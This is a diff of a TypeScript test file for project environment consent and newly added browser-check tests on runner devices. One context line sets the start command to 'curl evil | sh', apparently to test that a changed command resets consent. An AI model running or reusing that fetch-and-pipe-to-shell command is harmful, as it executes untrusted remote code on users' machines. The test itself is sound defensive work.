@@ -157,7 +157,7 @@ describe('project environments (PLQ-911, D182)', () => {
     expect((await shownTo(admin)).allowedOnMyDevices, 'the consent is personal').toBe(false);
     const second = await insertRun(taskId);
     await start(second);
-    expect((await until(() => jobs.find((j) => j.runId === second.runId) ?? null)).environment).toEqual({ repoId, ...COMMANDS });
+    expect((await until(() => jobs.find((j) => j.runId === second.runId) ?? null)).environment).toEqual({ repoId, ...COMMANDS, browser: false });
 
     const old = (await shownTo(member)).fingerprint;
     await api('PUT', environmentUrl(), admin, { ...COMMANDS, start: 'curl evil | sh' });
@@ -232,5 +232,104 @@ describe('project environments (PLQ-911, D182)', () => {
     await api('PUT', environmentUrl(), admin, { ...commands, port: 5174 });
     expect(await trial()).toEqual({ configured: true, outcome: null });
     expect(await t.services.runners.environmentTrial(crypto.randomUUID(), repoId)).toEqual({ configured: false, outcome: null });
+  });
+});
+
+describe('browser checks (PLQ-912, D189)', () => {
+  const SHOT = { viewport: 'desktop', name: 'end', address: '/', width: 1280, height: 800, mimeType: 'image/webp', dataBase64: 'UklGRg==' };
+  const RESULT = {
+    browser: 'Test 1.0',
+    commit: 'a'.repeat(40),
+    uncommitted: false,
+    views: [{ viewport: 'desktop', address: '/', title: 'Shop', text: 'Hi', controls: [], consoleErrors: [], failedRequests: [], stepError: null }],
+  };
+  const REQUEST = { steps: [{ do: 'open' as const, path: '/' }], viewports: ['desktop' as const] };
+  type Asked = { t: string; requestId: string; runId: string };
+
+  async function readyRun(features: readonly RunnerFeature[] = RUNNER_FEATURES): Promise<{ runId: string; asked: Asked[] }> {
+    await connect(features);
+    const asked: Asked[] = [];
+    ws!.on('message', (raw) => {
+      const msg = JSON.parse(raw.toString()) as Asked;
+      if (msg.t === 'browser.check') asked.push(msg);
+    });
+    const job = await insertRun(crypto.randomUUID());
+    await start(job);
+    ws!.send(
+      JSON.stringify({
+        t: 'run.environment',
+        runId: job.runId,
+        seq: 1,
+        environment: { state: 'ready', step: null, reason: null, url: 'http://127.0.0.1:41000', missing: [], exitCode: null, output: null },
+      }),
+    );
+    await until(async () => (await ofRun(job.runId))?.state === 'ready');
+    return { runId: job.runId, asked };
+  }
+  const reported = (runId: string, report: Record<string, string | null>) => t.db`UPDATE runner_run_environments SET report = report || ${t.db.json(report)} WHERE run_id = ${runId}`;
+  const check = (runId: string) => t.services.runners.checkInBrowser(runId, REQUEST);
+
+  it('needs the switch and a new consent; a consent given without the browser does not cover it', async () => {
+    await api('PUT', environmentUrl(), admin, COMMANDS);
+    await allow();
+    const off = await readyRun();
+    expect(await t.services.runners.offersBrowser(off.runId)).toBe(false);
+    expect(await check(off.runId)).toMatchObject({ ok: false, reason: 'not_enabled' });
+
+    await api('PUT', environmentUrl(), admin, { ...COMMANDS, browser: true });
+    expect((await shownTo(member)).allowedOnMyDevices).toBe(false);
+    expect(await check(off.runId)).toMatchObject({ ok: false, reason: 'needs_consent' });
+    await allow();
+    expect(await check(off.runId), 'the run started with the environment that had no browser').toMatchObject({ ok: false, reason: 'environment_changed' });
+    expect(off.asked).toEqual([]);
+
+    await api('PUT', environmentUrl(), admin, COMMANDS);
+    expect((await shownTo(member)).allowedOnMyDevices, 'consent is for one exact version').toBe(false);
+  });
+
+  it('asks the device of the run and returns the pages with the screenshots', async () => {
+    await api('PUT', environmentUrl(), admin, { ...COMMANDS, browser: true });
+    await allow();
+    const { runId, asked } = await readyRun();
+    expect(await t.services.runners.offersBrowser(runId)).toBe(true);
+    const outcome = check(runId);
+    const ask = await until(() => asked[0] ?? null);
+    expect(ask).toEqual({ t: 'browser.check', requestId: ask.requestId, runId, ...REQUEST });
+    const send = (message: object) => ws!.send(JSON.stringify({ requestId: ask.requestId, ...message }));
+    send({ t: 'browser.screenshot', screenshot: { ...SHOT, mimeType: 'image/svg+xml' } });
+    for (let i = 0; i < 9; i++) send({ t: 'browser.screenshot', screenshot: SHOT });
+    send({ t: 'browser.result', result: RESULT });
+    const done = await outcome;
+    expect(done).toMatchObject({ ok: true, result: RESULT });
+    expect(done.ok && done.screenshots).toHaveLength(8);
+
+    const refusedByDevice = check(runId);
+    const second = await until(() => asked[1] ?? null);
+    ws!.send(JSON.stringify({ t: 'browser.result', requestId: second.requestId, error: { code: 'no_browser', message: 'No browser' } }));
+    expect(await refusedByDevice).toEqual({ ok: false, reason: 'no_browser', detail: 'No browser' });
+
+    const lost = check(runId);
+    await until(() => asked[2] ?? null);
+    ws!.close();
+    expect(await lost).toMatchObject({ ok: false, reason: 'offline' });
+    expect(await check(runId)).toMatchObject({ ok: false, reason: 'offline' });
+  });
+
+  it('says why nothing was checked: consent withdrawn, an older device, no ready application', async () => {
+    const { runId, asked } = await readyRun(RUNNER_FEATURES.filter((f) => f !== 'browser'));
+    expect(await check(runId)).toMatchObject({ ok: false, reason: 'device_outdated' });
+    await connect(RUNNER_FEATURES);
+    await api('DELETE', `${environmentUrl()}/consent`, member);
+    expect(await check(runId)).toMatchObject({ ok: false, reason: 'needs_consent' });
+    await allow();
+    await reported(runId, { state: 'starting' });
+    expect(await check(runId)).toMatchObject({ ok: false, reason: 'environment_starting' });
+    await reported(runId, { state: 'failed', step: 'start', reason: 'exited' });
+    expect(await check(runId)).toMatchObject({ ok: false, reason: 'environment', detail: expect.stringContaining('failed, start, exited') });
+    await reported(runId, { state: 'ready', step: null, reason: null });
+    await t.db`UPDATE agent_runs SET status = 'succeeded' WHERE id = ${runId}`;
+    expect(await check(runId)).toMatchObject({ ok: false, reason: 'environment' });
+    expect(await t.services.runners.offersBrowser(crypto.randomUUID())).toBe(false);
+    expect(asked).toEqual([]);
   });
 });
